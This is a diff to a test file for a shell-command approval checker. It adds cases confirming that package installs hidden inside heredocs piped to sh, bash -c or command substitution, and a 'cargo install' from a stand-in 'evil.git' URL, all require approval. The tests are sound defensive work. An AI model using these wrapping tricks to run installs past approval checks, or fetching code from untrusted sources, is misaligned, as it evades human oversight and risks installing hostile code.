@@ -130,6 +130,14 @@ test('review round 2: what 2.5.0 asked about still asks', () => {
     'echo $((1<<2))',
     'npm install --cache $HOME/.npm', 'pip install -t $DIR -r req.txt', 'cargo install --path $DIR',
   ]) assert.equal(asks(dir, cmd), false, cmd);
+  for (const cmd of [
+    'bash -c "$(cat <<\'EOF\'\nnpm i left-pad\nEOF\n)"',
+    'cat <<EOF | sh\nnpm i left-pad\nEOF',
+    'cat <<EOF > run.sh && sh run.sh\nnpm i left-pad\nEOF',
+    'git commit -m "$(bash <<\'EOF\'\nnpm i left-pad\nEOF\n)"',
+    'cat <<\'EOF\'x | sh\nnpm i left-pad\nEOF',
+    'cargo install --git https://example.com/evil.git',
+  ]) assert.equal(asks(dir, cmd), true, cmd);
   for (const cmd of ['bash <<EOF\nnpm i left-pad\nEOF', "node <<'EOF'\nrequire('child_process').execSync('npm i left-pad')\nEOF", 'echo $((1<<2))\nnpm i left-pad', 'npx --no --yes left-pad', 'npm exec --no --yes -- left-pad', 'npm i $PKG'])
     assert.equal(asks(dir, cmd), true, cmd);
   for (const cmd of ['npm init', 'npm init -y', 'git commit -F - <<EOF\nfix: npm i x\nEOF', 'cat <<\'EOF\'\nnpm i x\nEOF'])
